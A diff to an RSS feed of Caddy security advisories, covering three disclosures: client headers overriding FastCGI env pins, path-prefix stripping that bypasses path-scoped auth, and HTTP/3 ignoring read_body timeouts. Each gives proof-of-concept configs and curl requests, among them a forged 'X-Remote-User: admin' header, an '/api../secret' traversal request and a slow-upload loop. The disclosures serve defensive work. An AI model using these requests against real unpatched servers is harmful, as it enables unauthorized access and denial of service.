@@ -7,7 +7,1472 @@
     <atom:link href="https://jrb0001.github.io/vulnfeed/feed.xml" rel="self"/>
     <docs>http://www.rssboard.org/rss-specification</docs>
     <generator>python-feedgen</generator>
-    <lastBuildDate>Wed, 23 Dec 2026 11:09:44 +0000</lastBuildDate>
+    <lastBuildDate>Thu, 24 Dec 2026 11:10:16 +0000</lastBuildDate>
+    <item>
+      <title>[MEDIUM] caddyserver/caddy — Client Request Headers Override Pinned FastCGI `env` Values, Allowing Identity Injection</title>
+      <link>https://github.com/caddyserver/caddy/security/advisories/GHSA-q34h-28rj-5hjm</link>
+      <description>CWE-287
+
+Affected:
+- go/github.com/caddyserver/caddy/v2 &gt;= 2.0.0, &lt;= 2.11.8 (patched: 2.11.9)
+
+---
+
+&gt; **AI/LLM disclosure (required by SECURITY.md).** I used an LLM (Claude, via Claude Code) for the investigation and for drafting this report. I directed the work, and I verified and edited the report myself: every request and response below was reproduced by hand against a locally built `caddy` before submitting. The LLM's involvement covers discovery, code analysis, construction of the proof of concept, and the first draft of this text. No part of this report was submitted without my review.&#13;
+&#13;
+## Summary&#13;
+&#13;
+`Transport.buildEnv` writes the operator's `env` entries into the FastCGI parameter map and then writes every client request header into the same map as `HTTP_&lt;NAME&gt;`. The header loop runs last, so the client wins.&#13;
+&#13;
+Whether an `env` entry pins anything therefore depends on nothing but the spelling of its key. A site that authenticates with `basic_auth` and pins the result for the application:&#13;
+&#13;
+```caddyfile&#13;
+basic_auth { alice &lt;bcrypt&gt; }&#13;
+transport fastcgi {&#13;
+	env HTTP_X_REMOTE_USER {http.auth.user.id}&#13;
+}&#13;
+```&#13;
+&#13;
+hands the application `admin` when alice authenticates and adds `X-Remote-User: admin`. Caddy still knows the request is alice — its own `REMOTE_USER` says so on the same request — but the value the application reads for identity is the client's.&#13;
+&#13;
+Affects **v2.0.0 through v2.11.8**. Fixed in **v2.11.9**.&#13;
+&#13;
+## Root cause&#13;
+&#13;
+`buildEnv` builds the map in three passes:&#13;
+&#13;
+```go&#13;
+modules/caddyhttp/reverseproxy/fastcgi/fastcgi.go   (master c290397c / v2.11.4)&#13;
+&#13;
+// 1. the standard CGI variables&#13;
+env := envVars{ "SCRIPT_FILENAME": …, "REMOTE_USER": authUser, … }&#13;
+env["SERVER_ADDR"] = ipStr                                      // :376&#13;
+&#13;
+// 2. the operator's configuration                    :417-420 master / :405-408 v2.11.4&#13;
+for key, value := range t.EnvVars {&#13;
+	env[key] = repl.ReplaceAll(value, "")&#13;
+}&#13;
+&#13;
+// 3. every client request header                     :422-427 master / :410-415 v2.11.4&#13;
+for field, val := range r.Header {&#13;
+	header := strings.ToUpper(field)&#13;
+	header = headerNameReplacer.Replace(header)                 // "-" -&gt; "_"  (:522)&#13;
+	env["HTTP_"+header] = strings.Join(val, ", ")&#13;
+}&#13;
+```&#13;
+&#13;
+Pass 3 writes into the same map as pass 2 and runs after it, so a client header overwrites the operator's entry for any key in the `HTTP_*` namespace.&#13;
+&#13;
+### The intended precedence is asserted by the project's own test&#13;
+&#13;
+Pass 2 running after pass 1 is deliberate — the operator is meant to override what Caddy computed, and the test suite says so by name:&#13;
+&#13;
+```go&#13;
+modules/caddyhttp/reverseproxy/fastcgi/fastcgi_test.go:394&#13;
+name:         "Explicitly configured SERVER_ADDR override",&#13;
+envVars:      map[string]string{"SERVER_ADDR": "192.168.1.100"},&#13;
+expectedAddr: "192.168.1.100",&#13;
+```&#13;
+&#13;
+So the ordering Caddy asserts for itself is *computed value &lt; operator configuration*. What pass 3 adds, and what is asserted nowhere, is *operator configuration &lt; client request*.&#13;
+&#13;
+### The same request has another directive that does hold&#13;
+&#13;
+`header_up` sets the value on the outbound request before the transport builds the map, and it replaces whatever the client sent. Measured on `v2.11.4`:&#13;
+&#13;
+| how the value is pinned | client sends nothing | client sends `X-Trusted: FORGED-BY-CLIENT` |&#13;
+|---|---|---|&#13;
+| `env HTTP_X_TRUSTED pinned-by-env` | `pinned-by-env` | **`FORGED-BY-CLIENT`** |&#13;
+| `header_up X-Trusted pinned-by-header_up` | `pinned-by-header_up` | **`pinned-by-header_up`** |&#13;
+| both together | `pinned-by-header_up` | `pinned-by-header_up` |&#13;
+&#13;
+`poc/header_up-comparison/Caddyfile` reproduces that — three ports, same value pinned three ways,&#13;
+served by the same backend.&#13;
+&#13;
+Two directives in the same `reverse_proxy` block, both of which read as "give the application this value", and only one survives a request that disagrees.&#13;
+&#13;
+## Releases Affected&#13;
+&#13;
+The three passes have been in this order since FastCGI support was written — `026df7c5` (`reverse_proxy: WIP refactor and support for FastCGI`, 2019-09-02), first released in **v2.0.0**. The reproduction below ran against a binary built from the `v2.11.4` tag.&#13;
+&#13;
+Only the `HTTP_*` namespace is reachable. Of the 28 standard variables `buildEnv` sets, exactly one — `HTTP_HOST` — lives in it, and its value comes from `r.Host`, which is client-supplied anyway. The prefix is a real boundary; what is exposed is whatever the operator puts inside it.&#13;
+&#13;
+## Steps To Reproduce&#13;
+&#13;
+`poc/shot.sh` does all of it. Everything runs on `127.0.0.1`; nothing is fetched at run time.&#13;
+&#13;
+```&#13;
+cd poc/_caddy-build-recipe &amp;&amp; go mod tidy &amp;&amp; go build -o caddy . &amp;&amp; cd -&#13;
+./shot.sh ./_caddy-build-recipe/caddy&#13;
+```&#13;
+&#13;
+The recipe is a `main.go` calling `caddycmd.Main()` plus a `go.mod` requiring `github.com/caddyserver/caddy/v2 v2.11.4`, so `caddy version` prints the released module version and checksum. Building `./cmd/caddy` from a source checkout reproduces this identically but reports `unknown`, since `Version()` reads the module from `debug.ReadBuildInfo().Deps` (`caddy.go:1003`).&#13;
+&#13;
+**Caddyfile** (`poc/Caddyfile`, verbatim — the bcrypt hash is for the password `alicepw`):&#13;
+&#13;
+```caddyfile&#13;
+{&#13;
+	auto_https off&#13;
+	admin off&#13;
+	debug&#13;
+}&#13;
+&#13;
+:8210 {&#13;
+	# Caddy authenticates the request itself.&#13;
+	basic_auth {&#13;
+		alice $2a$14$838MQSebh3nkeE36.JL5.eaUicegQVGPpf0Tu/svPtQEa7KheeZce&#13;
+	}&#13;
+&#13;
+	reverse_proxy 127.0.0.1:9010 {&#13;
+		transport fastcgi {&#13;
+			root /srv/app&#13;
+			split .php&#13;
+&#13;
+			# The application reads its identity from $_SERVER['HTTP_X_REMOTE_USER'],&#13;
+			# so the operator pins that to whoever Caddy just authenticated.&#13;
+			env HTTP_X_REMOTE_USER {http.auth.user.id}&#13;
+&#13;
+			# A second pin, on a key that does not start with HTTP_.&#13;
+			env SERVER_ADDR 192.168.1.100&#13;
+		}&#13;
+	}&#13;
+}&#13;
+```&#13;
+&#13;
+`poc/backend.go` is a 30-line FastCGI responder using `net/http/fcgi` that echoes what it received. Go's fcgi child turns `HTTP_*` params back into request headers, which is why `HTTP_X_REMOTE_USER` appears under `headers` and the rest under `params`.&#13;
+&#13;
+### Observed&#13;
+&#13;
+```&#13;
+[A] alice authenticates. No extra headers.&#13;
+    $ curl -u alice:alicepw http://127.0.0.1:8210/index.php&#13;
+      HTTP_X_REMOTE_USER  = 'alice'           &lt;- pinned by the operator&#13;
+      REMOTE_USER         = 'alice'           &lt;- set by Caddy, no HTTP_ prefix&#13;
+      SERVER_ADDR         = '192.168.1.100'&#13;
+&#13;
+[B] alice authenticates, and adds one header.&#13;
+    $ curl -u alice:alicepw -H 'X-Remote-User: admin' http://127.0.0.1:8210/index.php&#13;
+      HTTP_X_REMOTE_USER  = 'admin'           &lt;- pinned by the operator&#13;
+      REMOTE_USER         = 'alice'           &lt;- set by Caddy, no HTTP_ prefix&#13;
+      SERVER_ADDR         = '192.168.1.100'&#13;
+```&#13;
+&#13;
+Three things in [B] at once: the operator's pin is gone, Caddy's own `REMOTE_USER` still says `alice`, and `SERVER_ADDR` — pinned in the same `env` block — is untouched because a client header cannot produce a key without the `HTTP_` prefix.&#13;
+&#13;
+### `curl -v`, verbatim&#13;
+&#13;
+The response body is the application's view of what it received, so the transcript carries both&#13;
+halves. `SERVER_SOFTWARE` in it names the build.&#13;
+&#13;
+```&#13;
+── [A] alice authenticates. No extra headers.&#13;
+&#13;
+&gt; GET /index.php HTTP/1.1&#13;
+&gt; Host: 127.0.0.1:8210&#13;
+&gt; Authorization: Basic YWxpY2U6YWxpY2Vwdw==&#13;
+&gt;&#13;
+&lt; HTTP/1.1 200 OK&#13;
+&lt; Content-Type: application/json&#13;
+&lt; Content-Length: 599&#13;
+&lt;&#13;
+{"headers":{…,"X-Remote-User":["alice"]},&#13;
+ "params":{…,"REMOTE_USER":"alice","SERVER_ADDR":"192.168.1.100",&#13;
+           "SERVER_SOFTWARE":"Caddy/v2.11.4"}}&#13;
+&#13;
+── [B] alice authenticates, and adds one header.&#13;
+&#13;
+&gt; GET /index.php HTTP/1.1&#13;
+&gt; Host: 127.0.0.1:8210&#13;
+&gt; Authorization: Basic YWxpY2U6YWxpY2Vwdw==&#13;
+&gt; X-Remote-User: admin&#13;
+&gt;&#13;
+&lt; HTTP/1.1 200 OK&#13;
+&lt; Content-Type: application/json&#13;
+&lt; Content-Length: 599&#13;
+&lt;&#13;
+{"headers":{…,"X-Remote-User":["admin"]},&#13;
+ "params":{…,"REMOTE_USER":"alice","SERVER_ADDR":"192.168.1.100",&#13;
+           "SERVER_SOFTWARE":"Caddy/v2.11.4"}}&#13;
+```&#13;
+&#13;
+The `Authorization` header is the same in both. Caddy accepted it as alice both times — `REMOTE_USER`&#13;
+says `alice` in both — and delivered `admin` as the pinned identity in the second.&#13;
+&#13;
+### Debug log&#13;
+&#13;
+Caddy's own record of the parameter map it built, so no application sits between the claim and the evidence. Run with `debug` in the global options block; trimmed to the four keys under discussion.&#13;
+&#13;
+```json&#13;
+{"logger":"http.reverse_proxy.transport.fastcgi","msg":"roundtrip","env":{"SCRIPT_FILENAME":"/srv/app/index.php","HTTP_X_REMOTE_USER":"alice","REMOTE_USER":"alice","SERVER_ADDR":"192.168.1.100"}}&#13;
+{"logger":"http.reverse_proxy.transport.fastcgi","msg":"roundtrip","env":{"REMOTE_USER":"alice","SERVER_ADDR":"192.168.1.100","SCRIPT_FILENAME":"/srv/app/index.php","HTTP_X_REMOTE_USER":"admin"}}&#13;
+```&#13;
+&#13;
+The second line is Caddy sending `admin` as the pinned identity for a request it authenticated as `alice`.&#13;
+&#13;
+### Screenshot&#13;
+&#13;
+`poc/screenshot-fastcgi-env-override.png` — both requests in one terminal, from `poc/shot.sh`. The first line is the version and module checksum, so the run is tied to the release rather than to a local tree.&#13;
+&#13;
+## Impact&#13;
+&#13;
+The `env` directive is how an operator hands a FastCGI application a value it should be able to trust. When the key is in the `HTTP_*` namespace, the value the application actually receives is whichever one the client sent — and in PHP, and in CGI generally, a proxy-supplied request header *is* an `HTTP_*` variable, so `HTTP_*` is exactly the namespace an operator reaches for when the application expects a header-shaped identity.&#13;
+&#13;
+The failure is silent. Testing the configuration the ordinary way shows the pinned value, because the tester does not send the header. The pin only stops holding when someone sends it deliberately.&#13;
+&#13;
+**CVSS 3.1: 8.1 (High)** — `AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:H/A:N`, CWE-287 (Improper Authentication)&#13;
+&#13;
+That is the same vector and the same weakness the project assigned to the two closest advisories, both of which are a client-supplied header overriding an identity the operator meant to control:&#13;
+&#13;
+- **GHSA-7r4p-vjf4-gxv4** — `forward_auth copy_headers` does not strip client-supplied headers → identity injection and privilege escalation.&#13;
+- **GHSA-f59h-q822-g45g** — FastCGI header normalization bypass in `forward_auth copy_headers`.&#13;
+&#13;
+I want to be straight about where mine differs, because it bears on the score. In those two the header is *the* documented identity mechanism, so an application trusting it is the intended design. Here the operator has improvised: `env HTTP_X_REMOTE_USER` is not a documented pattern, and `REMOTE_USER` — which Caddy already sets from `{http.auth.user.id}` and which a client cannot reach — is the standard way to pass the authenticated identity to a FastCGI application. If you weigh that difference more heavily than I have, `AV:N/AC:L/PR:L/UI:N/S:U/C:L/I:L/A:N` = 5.4 is the conservative reading, scoring only the fact that the delivered value is attacker-chosen rather than operator-chosen. I have shown the escalation end to end and scored it accordingly, but the call is yours.&#13;
+&#13;
+### An open PR asserts exactly this property — for one header name&#13;
+&#13;
+**#7934** (`fastcgi: fix HTTPoxy vulnerability`, opened 2026-08-10) adds a guard to the top of the&#13;
+same header loop:&#13;
+&#13;
+```go&#13;
+for field, val := range r.Header {&#13;
++       if http.CanonicalHeaderKey(field) == "Proxy" {&#13;
++               continue&#13;
++       }&#13;
+        header := strings.ToUpper(field)&#13;
+        ...&#13;
+```&#13;
+&#13;
+Its test has a case named `configured HTTP_PROXY is preserved`, with this comment:&#13;
+&#13;
+```go&#13;
+// The filter must only drop the *client* header; an explicitly&#13;
+// configured env var is trusted and must survive.&#13;
+tr := Transport{EnvVars: map[string]string{"HTTP_PROXY": "http://trusted.example:3128"}}&#13;
+...&#13;
+assert.Equal(t, "http://trusted.example:3128", env["HTTP_PROXY"])&#13;
+```&#13;
+&#13;
+That is the property this report is about, stated by someone else, about this function, in a&#13;
+change opened the same week. It passes only because `Proxy` is now skipped. For every other key in&#13;
+the `HTTP_*` namespace an explicitly configured env var is still not preserved — including&#13;
+`HTTP_X_REMOTE_USER` above, since `X-Remote-User` is not `Proxy`.&#13;
+&#13;
+So #7934 is not a duplicate of this: it removes one header name from the loop, not the ordering&#13;
+between the operator's configuration and the request. Fixing the ordering would also make its&#13;
+HTTPoxy case hold without a name-specific guard, though the guard is still worth having, because&#13;
+`Proxy` is dangerous even when the operator has configured nothing.&#13;
+&#13;
+### On the misconfiguration exclusion&#13;
+&#13;
+Your policy puts "vulnerabilities caused by misconfigurations" out of scope — it is possible to craft&#13;
+a configuration that is unsafe, and that is the operator's problem. I do not think this is one, and I&#13;
+would rather argue it than have you find the objection yourself.&#13;
+&#13;
+Nothing in that configuration is unsafe on its face. Caddy authenticates the request. The operator&#13;
+then hands the authenticated identity to the application and does not let the client supply it. Every&#13;
+part of that is what you would want someone to do. What makes it unsafe is invisible from the&#13;
+configuration: the pin is discarded, and there is no way to see that from the Caddyfile, from the&#13;
+`env` doc comment, or from testing the site — because a tester does not send the header.&#13;
+&#13;
+The comparison inside the same `env` block is what settles it for me. `SERVER_ADDR` holds and&#13;
+`HTTP_X_REMOTE_USER` does not, and the difference is the key's prefix. Meanwhile the project's own&#13;
+test asserts that an explicit `env` entry beats the value Caddy computed. So the operator's&#13;
+expectation — configuration wins — is the one Caddy documents and tests. It just stops being true for&#13;
+keys a request header can reach, and nothing says so.&#13;
+&#13;
+If you nonetheless read `env HTTP_*` as the unsafe craft, the fix I suggest below is one line and&#13;
+removes the class rather than the instance, and a sentence in the `env` doc comment would do most of&#13;
+the work on its own.&#13;
+&#13;
+## Scope and limits — stated plainly&#13;
+&#13;
+- The operator must use `env` with a key in the `HTTP_*` namespace. That is not the documented way to pass an authenticated identity; `REMOTE_USER` is, and it is unaffected. The realistic case is an application that reads a header-shaped variable — the shape any application behind a proxy expects — and an operator pinning it so the client cannot supply it. That pin does not hold.&#13;
+- The `env` field's entire doc comment is `// Extra environment variables.` (`fastcgi.go:75`). Nothing states which source wins, and the answer differs depending on whether the key starts with `HTTP_`.&#13;
+- `header_up` does hold (measured above), so there is a correct way to do this today — it is just not the one the `env` directive appears to offer.&#13;
+- **This is not the GHSA-f59h collision.** That advisory was about two different header names folding onto one parameter name. Here a single name is involved and the collision is between the client and the operator's own configuration. The default underscore filter added for it does not help: `X-Remote-User` contains no underscore and becomes `HTTP_X_REMOTE_USER` through the `-` → `_` replacement in `headerNameReplacer` (`fastcgi.go:522`), which runs after that filter.&#13;
+- I found no issue, pull request or advisory describing this. Searched: the published repository advisories, open and closed issues and pull requests for `fastcgi env`, `buildEnv` and `HTTP_` parameter handling, and the commit history of `fastcgi.go` around `EnvVars`. The one open PR touching this function is **#7934**, discussed above — same loop, different problem.&#13;
+&#13;
+## Suggested mitigation&#13;
+&#13;
+Describing the property rather than a diff.&#13;
+&#13;
+An explicit `env` entry should not be silently replaced by a request header. Two shapes achieve it: write the client headers into the map *before* the config entries, so the existing precedence (computed value, then configuration) extends to cover the request as the lowest-priority source; or keep the order and skip the assignment in the header loop when the key is already present in `t.EnvVars`. The first keeps one rule for the whole function and matches what the `SERVER_ADDR` test already asserts.&#13;
+&#13;
+Either way it would be worth saying in the `env` doc comment which source wins.&#13;
+&#13;
+## Attached&#13;
+[caddy-fastcgi-env-poc.zip](https://github.com/user-attachments/files/30907292/caddy-fastcgi-env-poc.zip)&#13;
+&#13;
+`poc/shot.sh` · `poc/Caddyfile` · `poc/backend.go` · `poc/show.py` · `poc/screenshot-fastcgi-env-override.png` · `poc/header_up-comparison/` · `poc/_caddy-build-recipe/`&#13;
+&#13;
+## Credit&#13;
+&#13;
+Jebeen Lee (GitHub: `JebeenLee`)&#13;
+</description>
+      <guid isPermaLink="false">GHSA-q34h-28rj-5hjm</guid>
+      <category>MEDIUM</category>
+      <category>caddyserver/caddy</category>
+      <pubDate>Thu, 24 Dec 2026 09:47:17 +0000</pubDate>
+    </item>
+    <item>
+      <title>[HIGH] caddyserver/caddy — handle_path and uri strip_prefix may produce non-canonical paths that bypass path-scoped authorization</title>
+      <link>https://github.com/caddyserver/caddy/security/advisories/GHSA-78xx-29qj-496p</link>
+      <description>CVSS 8.2 (CVSS:4.0/AV:N/AC:L/AT:P/PR:N/UI:N/VC:H/VI:N/VA:N/SC:N/SI:N/SA:N) · CWE-863
+
+Affected:
+- go/github.com/caddyserver/caddy/v2 &lt;= 2.11.4 (patched: 2.11.5)
+
+---
+
+### Summary&#13;
+&#13;
+`handle_path` and `uri strip_prefix` can rewrite the request path into a non-canonical form. Path matchers evaluated afterwards may no longer match, while `file_server` can resolve the same path to a file beneath the configured root. A path-scoped authorization directive may therefore be silently bypassed.&#13;
+&#13;
+### Details&#13;
+&#13;
+`trimPathPrefix` in `modules/caddyhttp/rewrite/rewrite.go` returns `escapedPath[iPath:]`, and `changePath` installs that value as `req.URL.Path` without ensuring that the result is absolute and canonical.&#13;
+&#13;
+This can produce:&#13;
+&#13;
+- an empty path when the request path equals the prefix;&#13;
+- a relative path when the remainder does not begin with `/`;&#13;
+- unresolved dot segments exposed by removing the prefix.&#13;
+&#13;
+For example:&#13;
+&#13;
+```text&#13;
+/foo           -&gt; ""&#13;
+/foobar        -&gt; "bar"&#13;
+/api../secret  -&gt; "../secret"&#13;
+```&#13;
+&#13;
+`file_server` still resolves these paths because `SanitizedPathJoin` prepends a separator before cleaning. In the dot-segment case, `../secret` does not match `/secret*`, but `SanitizedPathJoin` resolves it beneath the site root as `secret`.&#13;
+&#13;
+The matcher and handler therefore interpret the same request differently, and the disagreement is on the permissive side.&#13;
+&#13;
+`uri strip_prefix` remains a literal prefix operation. The vulnerability is not that the prefix may end within a path segment. The defect is that the resulting path is not rooted and canonicalized before downstream matchers and handlers evaluate it.&#13;
+&#13;
+### PoC&#13;
+&#13;
+The following configuration demonstrates the empty and relative path cases:&#13;
+&#13;
+```caddyfile&#13;
+127.0.0.1:9300 {&#13;
+	bind 127.0.0.1&#13;
+	root * site&#13;
+&#13;
+	handle_path /foo* {&#13;
+		basic_auth /* {&#13;
+			alice &lt;bcrypt hash&gt;&#13;
+		}&#13;
+&#13;
+		file_server&#13;
+	}&#13;
+}&#13;
+```&#13;
+&#13;
+`site/index.html` contains `ROOT INDEX SECRET`; `site/bar` contains `INNER SECRET`.&#13;
+&#13;
+```text&#13;
+curl -v http://127.0.0.1:9300/foo/            -&gt; 401&#13;
+curl -v http://127.0.0.1:9300/foo             -&gt; 200, body: ROOT INDEX SECRET&#13;
+curl -v http://127.0.0.1:9300/foo/index.html  -&gt; 401&#13;
+curl -v http://127.0.0.1:9300/foobar          -&gt; 200, body: INNER SECRET&#13;
+```&#13;
+&#13;
+Replacing the handlers with `respond "path={path}"` shows the cause directly: `/foo/bar` gives `path=/bar`, `/foobar` gives `path=bar`, and `/foo` gives an empty `path=`.&#13;
+&#13;
+The following configuration demonstrates the dot-segment case:&#13;
+&#13;
+```caddyfile&#13;
+127.0.0.1:9710 {&#13;
+	bind 127.0.0.1&#13;
+	root * site&#13;
+&#13;
+	uri strip_prefix /api&#13;
+&#13;
+	basic_auth /secret* {&#13;
+		alice &lt;bcrypt hash&gt;&#13;
+	}&#13;
+&#13;
+	file_server&#13;
+}&#13;
+```&#13;
+&#13;
+With `site/secret` present:&#13;
+&#13;
+```text&#13;
+curl -v http://127.0.0.1:9710/secret        -&gt; 401&#13;
+curl -v http://127.0.0.1:9710/api/secret    -&gt; 401&#13;
+curl -v http://127.0.0.1:9710/api../secret  -&gt; 200, body: site/secret&#13;
+```&#13;
+&#13;
+The final request is rewritten to `../secret`. The authorization matcher does not match it, while `file_server` resolves it beneath the site root as `secret`.&#13;
+&#13;
+A control using the named matcher `@prot path bar` without a leading slash causes `/foobar` to return 401. This confirms that the authentication module and handler chain work; the bypass is caused by the malformed value passed to the path matcher.&#13;
+&#13;
+### Impact&#13;
+&#13;
+An unauthenticated remote attacker may read files that a path-scoped directive was intended to protect.&#13;
+&#13;
+Exploitation requires `handle_path` or `uri strip_prefix` to run before path-scoped authorization and a later handler such as `file_server` to interpret the non-canonical path differently.&#13;
+&#13;
+The demonstrated impact is limited to confidentiality. With `reverse_proxy` as the inner handler, the bypassed request fails with 502 and does not reach the backend, so no write action or proxied API access has been demonstrated.&#13;
+&#13;
+Affected: **2.11.4** (current release) and `master`.&#13;
+&#13;
+Distinct from GHSA-4xrr-hq4w-6vf4, which concerns unescaped backslashes in glob patterns in the file matcher.&#13;
+&#13;
+### AI assistance disclosure&#13;
+&#13;
+I used Claude (Opus 5) and OpenAI Codex for source review, hypothesis generation, and building and running the local test fixture. I reproduced the behaviour myself against Caddy v2.11.4 and wrote this report in my own words.&#13;
+&#13;
+If this report is valid and a patch is released, I would like to be credited as Maksim Hayder (GitHub: torjan0).&#13;
+</description>
+      <guid isPermaLink="false">GHSA-78xx-29qj-496p</guid>
+      <category>HIGH</category>
+      <category>caddyserver/caddy</category>
+      <pubDate>Thu, 24 Dec 2026 09:45:30 +0000</pubDate>
+    </item>
+    <item>
+      <title>[MEDIUM] caddyserver/caddy — servers.timeouts.read_body is not applied to HTTP/3, leaving slow-body uploads unbounded</title>
+      <link>https://github.com/caddyserver/caddy/security/advisories/GHSA-vcm3-56cf-hwwg</link>
+      <description>CVSS 5.3 (CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:L) · CWE-770
+
+Affected:
+- go/github.com/caddyserver/caddy/v2 &lt;= 2.11.4 (patched: 2.11.5)
+
+---
+
+## LLM ("AI") use disclosure&#13;
+&#13;
+Your policy requires this and asks for the extent of it, so here it is in full and&#13;
+without hedging.&#13;
+&#13;
+I am a penetration tester, not a Go developer. The finding is mine: the research&#13;
+project, the attack concept, the decision to measure the backend leg rather than the&#13;
+client, and the design of the HTTP/1.1 control arm. **The patch is not mine, and I was&#13;
+never going to be able to write it** — that is not the job I do. An LLM coding assistant&#13;
+(Claude) wrote the Go, and it also built the test harness, ran the matrix, and found the&#13;
+two source locations. I verified the citations by hand against the v2.11.4 tag, and I&#13;
+ran the patched binary against the reproducer myself before sending this. This testing was not performed to find Caddy vulnerabilities, it was done while developing an HTTP/3 tool kit.&#13;
+&#13;
+I include the patch because your policy asks for one and because a demonstrated fix is&#13;
+more useful than a description of one — not because I am claiming the standing to tell&#13;
+you how Caddy should be written.&#13;
+&#13;
+So: **discovery human, testing and source analysis AI-assisted, patch AI-written,&#13;
+everything verified by me.** I would rather tell you that plainly than have you find it&#13;
+in the code style. I am a human, I will be the one replying in this thread, and if the&#13;
+patch is wrong in a way I did not catch, say so and I will not argue about it. If we meet IRL, I will be the first to explain how much I do not know.&#13;
+&#13;
+---&#13;
+&#13;
+## Summary&#13;
+&#13;
+`servers.timeouts.read_body` is documented as the mitigation for this attack:&#13;
+&#13;
+&gt; **read_body** — how long to allow a read from a client's upload. Setting this to a&#13;
+&gt; short, non-zero value **can mitigate slowloris attacks**, but may also affect&#13;
+&gt; legitimately slow clients. Defaults to no timeout.&#13;
+&#13;
+It works over HTTP/1.1 and HTTP/2. It has **no effect on HTTP/3**, because the value is&#13;
+only ever written onto `net/http.Server`, and HTTP/3 is served by quic-go's&#13;
+`http3.Server`, which never receives it.&#13;
+&#13;
+The result is that an operator who read the hardening guidance, set `read_body`, and left&#13;
+HTTP/3 at its default (enabled) is not protected, and nothing in the logs or config&#13;
+validation indicates that. A single client trickling one byte every few seconds holds a&#13;
+request — and the upstream connection behind it — open indefinitely.&#13;
+&#13;
+I want to be direct about scope, because your policy excludes misconfiguration: this is&#13;
+**not** a report that Caddy's defaults are unsafe. It is that the documented setting&#13;
+silently does not apply on one protocol. I tested a stock config too, and it behaves&#13;
+identically, so there is no configuration available that is both documented and&#13;
+effective.&#13;
+&#13;
+## Steps to reproduce&#13;
+&#13;
+No containers, VMs or cloud services. Official release binary, `curl`, `openssl`, and a&#13;
+68-line Python stdlib backend. Everything is in the attached archive; `reproduce.sh`&#13;
+runs the whole thing.&#13;
+&#13;
+```sh&#13;
+bash reproduce.sh&#13;
+```&#13;
+&#13;
+Doing it by hand:&#13;
+&#13;
+**1. Minimal config** (`Caddyfile`, complete and unredacted):&#13;
+&#13;
+```&#13;
+{&#13;
+	auto_https off&#13;
+	debug&#13;
+	servers {&#13;
+		timeouts {&#13;
+			read_body 5s&#13;
+		}&#13;
+	}&#13;
+}&#13;
+&#13;
+https://localhost:8443 {&#13;
+	tls cert.pem key.pem&#13;
+	reverse_proxy 127.0.0.1:8080&#13;
+}&#13;
+```&#13;
+&#13;
+(`debug` is there because your policy asks for full debug logs; the finding does not&#13;
+depend on it.)&#13;
+&#13;
+**2. A self-signed cert**, so no CA install and no sudo:&#13;
+&#13;
+```sh&#13;
+openssl req -x509 -newkey rsa:2048 -keyout key.pem -out cert.pem -days 30 -nodes \&#13;
+    -subj "/CN=localhost" -addext "subjectAltName=DNS:localhost,IP:127.0.0.1"&#13;
+```&#13;
+&#13;
+**3. A backend that reads the request body** before responding, as any real HTTP/1.1&#13;
+server does (`backend.py`, standard library only). This matters: a backend that answers&#13;
+the request headers alone lets Caddy release the upstream connection immediately, which&#13;
+hides the behaviour entirely.&#13;
+&#13;
+```sh&#13;
+python3 backend.py 8080 &amp;&#13;
+./caddy start --config Caddyfile --adapter caddyfile&#13;
+```&#13;
+&#13;
+**4. The same slow upload over each protocol** — one body byte every 2 seconds for 30&#13;
+seconds, against a 5-second `read_body`:&#13;
+&#13;
+```sh&#13;
+{ for i in $(seq 1 15); do printf 'x'; sleep 2; done; } | \&#13;
+    curl -v -k -T - --http1.1     https://localhost:8443/&#13;
+&#13;
+{ for i in $(seq 1 15); do printf 'x'; sleep 2; done; } | \&#13;
+    curl -v -k -T - --http3-only  https://localhost:8443/&#13;
+```&#13;
+&#13;
+## Result&#13;
+&#13;
+Caddy `v2.11.4 h1:XKxkMTgNSizEvKG6QHue6cAsFOteU2qA61w2tKkCWi0=`, official&#13;
+`caddy_2.11.4_linux_amd64.tar.gz`:&#13;
+&#13;
+| | HTTP/1.1 | HTTP/3 |&#13;
+|---|---|---|&#13;
+| **upstream connection at the backend** | **closed after 4.99 s** | **held 30.95 s** |&#13;
+| curl finished at | 6.07 s | 31.21 s |&#13;
+&#13;
+These are the numbers in the attached `evidence/` logs, from a single run of&#13;
+`reproduce.sh`.&#13;
+&#13;
+The HTTP/1.1 column is the control, and it is the point of the test: `read_body 5s` is&#13;
+demonstrably working on this exact binary, cutting the upstream hold to the configured&#13;
+5 seconds. The HTTP/3 request, in the same run against the same server with the same&#13;
+setting, ran to completion with the upstream pinned throughout.&#13;
+&#13;
+### Repeated, because one run is not a result&#13;
+&#13;
+Ten runs per protocol, identical client behaviour, same server, 16-second hold against&#13;
+`read_body 5s`:&#13;
+&#13;
+| stock v2.11.4, n=10 each | HTTP/1.1 | HTTP/3 |&#13;
+|---|---|---|&#13;
+| upstream aborted at **5.00 s** | **10 / 10** | 0 / 10 |&#13;
+| upstream held the full window | 0 / 10 | **10 / 10** |&#13;
+| client status code | 7× `200`, 3× `504` | 10× `200` |&#13;
+&#13;
+Enforcement is completely deterministic in both directions: HTTP/1.1 was cut at 5.00 s&#13;
+every single time, HTTP/3 was never cut. The upstream connection lifetime is the&#13;
+measurement throughout this report, and it does not wobble.&#13;
+&#13;
+**The client status code does wobble, and only on the arm that actually gets aborted.**&#13;
+On HTTP/1.1 the same request produced `200` seven times and `504` three times. (The ten&#13;
+HTTP/3 `200`s are not part of that — those requests completed normally, because nothing&#13;
+aborted them.)&#13;
+&#13;
+I looked into it far enough to say what it is not. Caddy's `statusError`&#13;
+(`modules/caddyhttp/reverseproxy/reverseproxy.go:1607-1626`) maps a `net.Error` with&#13;
+`Timeout() == true` to `504`, `context.Canceled` to `499`, and everything else to `502`.&#13;
+We never see `499` or `502`, and a `200` with `Content-Length: 0` is what Go emits when a&#13;
+handler returns having written nothing — so in those runs the proxy handler is returning&#13;
+**no error at all**, rather than an error being suppressed. Beyond that I have not chased&#13;
+it, and I am not claiming it as part of this report.&#13;
+&#13;
+It may be worth a look on your side independently of this finding: a client whose upload&#13;
+was cut off by `read_body` receives `200 OK` most of the time, for a `PUT` that never&#13;
+completed. I raise it as an observation, not a claim.&#13;
+&#13;
+Full `curl -v` output for both arms, the backend log and Caddy's debug log are in&#13;
+`evidence/`.&#13;
+&#13;
+Two things I checked before believing the result, in case they are your first questions:&#13;
+&#13;
+- **The directive is not being silently discarded.** `caddy adapt` on this Caddyfile&#13;
+  emits `"read_timeout": 5000000000` in the server config.&#13;
+- **Adding the other timeouts does not help.** With `read_body`, `read_header`, `write`&#13;
